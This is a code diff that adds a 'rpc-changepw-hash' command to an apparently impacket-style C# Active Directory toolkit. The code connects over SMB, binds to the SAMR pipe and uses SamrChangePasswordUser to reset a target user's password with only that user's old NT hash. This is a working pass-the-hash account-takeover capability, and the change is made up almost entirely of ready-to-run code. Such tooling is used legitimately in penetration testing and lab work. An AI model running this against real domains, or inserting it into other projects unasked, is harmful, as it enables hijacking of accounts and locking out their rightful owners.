@@ -5433,6 +5433,75 @@ switch (args[0])
         return 1;
     }
 
+    case "rpc-changepw-hash":
+    {
+        // changepasswd (SAMR hash path): change a target account's password proving the OLD NT hash
+        // (pass-the-hash password change), via SamrChangePasswordUser (opnum 38). Port of impacket's
+        // hSamrChangePasswordUser. No plaintext old password, no admin rights needed (knowledge of the
+        // old NT hash is the proof). Sets a NEW plaintext password (new NT + LM derived). Lab/write.
+        const string cpUsage = "usage: rpc-changepw-hash <[domain/]user[:password]@host> <target-user> <old-nthash-hex> <new-password> [port]";
+        Creds _c = Creds.ResolveOrExit(args, 1, cpUsage);
+        string host = _c.Host, user = _c.User, password = _c.PasswordOrEmpty, domain = _c.DomainOrEmpty;
+        int ci = _c.NextIndex;
+        if (ci + 2 >= args.Length) { Console.Error.WriteLine(cpUsage); return 2; }
+        string targetUser = args[ci++];
+        string oldNtHex = args[ci++];
+        string newPassword = args[ci++];
+        int port = args.Length > ci ? int.Parse(args[ci]) : 445;
+
+        byte[] oldNt;
+        try { oldNt = Convert.FromHexString(oldNtHex); }
+        catch { Console.Error.WriteLine("old-nthash must be 32 hex chars (the NT hash)."); return 2; }
+        if (oldNt.Length != 16) { Console.Error.WriteLine("old-nthash must be 16 bytes (32 hex chars)."); return 2; }
+        byte[] newNt = DotNetPacket.Protocols.Ntlm.NtlmCrypto.NtHash(newPassword);
+        byte[] newLm = DotNetPacket.Protocols.Ntlm.NtlmCrypto.LmOwfV1(newPassword);
+
+        using var client = new Smb2Client();
+        client.Connect(host, port);
+        client.Negotiate();
+        Smb2LoginResult login = client.Login(domain, user, password);
+        if (!login.Authenticated)
+        {
+            Console.Error.WriteLine($"Login failed: {NtStatus.Describe(login.Round2Status)}");
+            return 1;
+        }
+
+        Smb2TreeConnectResult ipc = client.TreeConnect($@"\\{host}\IPC$");
+        DcerpcPipe pipe = DcerpcPipe.Open(client, ipc.TreeId, DcerpcInterface.Samr.Pipe);
+        pipe.Bind(DcerpcInterface.Samr);
+
+        SamrHandleResult server = Samr.Connect(pipe);
+        SamrEnumResult domains = Samr.EnumerateDomains(pipe, server.Handle);
+        string accountDomain = domains.Entries.Count > 0 ? domains.Entries[0].Name : string.Empty;
+        (SamrSid? sid, _) = Samr.LookupDomain(pipe, server.Handle, accountDomain);
+        if (sid is null)
+        {
+            Console.Error.WriteLine($"Could not resolve account domain '{accountDomain}'.");
+            return 1;
+        }
+        SamrHandleResult dom = Samr.OpenDomain(pipe, server.Handle, sid);
+        SamrNameMapping resolved = Samr.LookupNames(pipe, dom.Handle, new[] { targetUser })[0];
+        if (resolved.Rid == 0)
+        {
+            Console.Error.WriteLine($"[-] User '{targetUser}' not found in {accountDomain}.");
+            Samr.CloseHandle(pipe, dom.Handle);
+            return 1;
+        }
+        SamrHandleResult uh = Samr.OpenUser(pipe, dom.Handle, resolved.Rid);
+
+        Console.WriteLine($"rpc-changepw-hash (SAMR SamrChangePasswordUser) on {host}: {accountDomain}\\{targetUser} (RID {resolved.Rid})");
+        uint rc = Samr.ChangePasswordUser(pipe, uh.Handle, oldNt, newNt, newLm);
+        Samr.CloseHandle(pipe, uh.Handle);
+        Samr.CloseHandle(pipe, dom.Handle);
+        if (rc == 0)
+        {
+            Console.WriteLine($"[+] Password changed for {targetUser} (proved old NT hash).");
+            return 0;
+        }
+        Console.Error.WriteLine($"[-] ChangePasswordUser failed: {NtStatus.Describe(rc)} (wrong old NT hash or policy).");
+        return 1;
+    }
+
     case "rpc-addcomputer":
     {
         // addcomputer.py (SAMR method): create a machine account via SamrCreateUser2InDomain -
